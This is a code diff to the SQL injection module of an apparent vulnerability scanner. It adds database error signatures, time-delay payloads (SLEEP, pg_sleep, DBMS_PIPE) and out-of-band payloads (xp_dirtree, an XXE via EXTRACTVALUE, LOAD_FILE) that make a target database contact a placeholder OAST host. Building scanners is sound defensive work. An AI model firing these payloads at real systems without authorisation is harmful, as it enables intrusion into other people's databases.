@@ -1,4 +1,5 @@
-// SQL injection (CWE-89): database errors, boolean differences and time delays.
+// SQL injection (CWE-89): database errors, boolean differences, time delays and out-of-band
+// lookups ({{oast:sqli-oob}}, filed when the hit arrives).
 
 fn sql_errors() {
     [
@@ -8,7 +9,10 @@ fn sql_errors() {
         "quoted string not properly terminated", "SQLite/JDBCDriver", "SQLite\\.Exception",
         "SQLITE_ERROR", "sqlite3\\.OperationalError", "Unclosed quotation mark after the character string",
         "Microsoft SQL Native Client error", "\\[SQL Server\\]", "ODBC SQL Server Driver",
-        "SQLSTATE\\[", "Incorrect syntax near"
+        "SQLSTATE\\[", "Incorrect syntax near", "DB2 SQL error", "SQLCODE=-?[0-9]+",
+        "org\\.hsqldb\\.jdbc", "org\\.h2\\.jdbc", "Sybase message", "com\\.mysql\\.jdbc",
+        "org\\.postgresql\\.util\\.PSQLException", "Microsoft OLE DB Provider for SQL Server",
+        "near \".+\": syntax error"
     ]
 }
 
@@ -63,19 +67,31 @@ fn check(ex) {
                 }
             }
         }
-        if hit || base.ms > 3000 { continue; }
         // Time: the server waits 5 s.
-        for q in kg_time(["' AND SLEEP(5)-- -", "'; WAITFOR DELAY '0:0:5'-- -", "'||pg_sleep(5)-- -", " AND SLEEP(5)", "1; SELECT pg_sleep(5)"]) {
-            let r = scan.probe(ex.id, p.id, p.value + q);
-            if r.ms >= base.ms + 4500 {
-                let again = scan.probe(ex.id, p.id, p.value + q);
-                if again.ms >= base.ms + 4500 {
-                    found.push(kg_issue("sqli-time", "SQL injection (time-based)", "high", "firm", p, again,
-                        "payload " + q + " delayed the response by " + (again.ms - base.ms) + " ms (twice)",
-                        "A database sleep function in the value delayed the response, so the value runs as SQL.",
-                        "89", remediation()));
-                    break;
+        if !hit && base.ms <= 3000 {
+            for q in kg_time(["' AND SLEEP(5)-- -", "'; WAITFOR DELAY '0:0:5'-- -", "'||pg_sleep(5)-- -", " AND SLEEP(5)", "1; SELECT pg_sleep(5)", "'||DBMS_PIPE.RECEIVE_MESSAGE('kg',5)||'", "' AND 1=(SELECT 1 FROM PG_SLEEP(5))-- -"]) {
+                let r = scan.probe(ex.id, p.id, p.value + q);
+                if r.ms >= base.ms + 4500 {
+                    let again = scan.probe(ex.id, p.id, p.value + q);
+                    if again.ms >= base.ms + 4500 {
+                        found.push(kg_issue("sqli-time", "SQL injection (time-based)", "high", "firm", p, again,
+                            "payload " + q + " delayed the response by " + (again.ms - base.ms) + " ms (twice)",
+                            "A database sleep function in the value delayed the response, so the value runs as SQL.",
+                            "89", remediation()));
+                        hit = true;
+                        break;
+                    }
                 }
+            }
+        }
+        // Out-of-band: the database resolves a fresh OAST domain (filed when the hit arrives).
+        if !hit && kg_strength() != "low" {
+            for q in [
+                "';EXEC master..xp_dirtree '//{{oast:sqli-oob}}/a'-- -",
+                "'||(SELECT EXTRACTVALUE(xmltype('<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % k SYSTEM \"http://{{oast:sqli-oob}}/\">%k;]>'),'/l') FROM dual)||'",
+                "' AND LOAD_FILE(CONCAT('\\\\\\\\','{{oast:sqli-oob}}','\\\\a'))-- -"
+            ] {
+                kg_blind(ex.id, p.id, p.value + q, #{});
             }
         }
     }
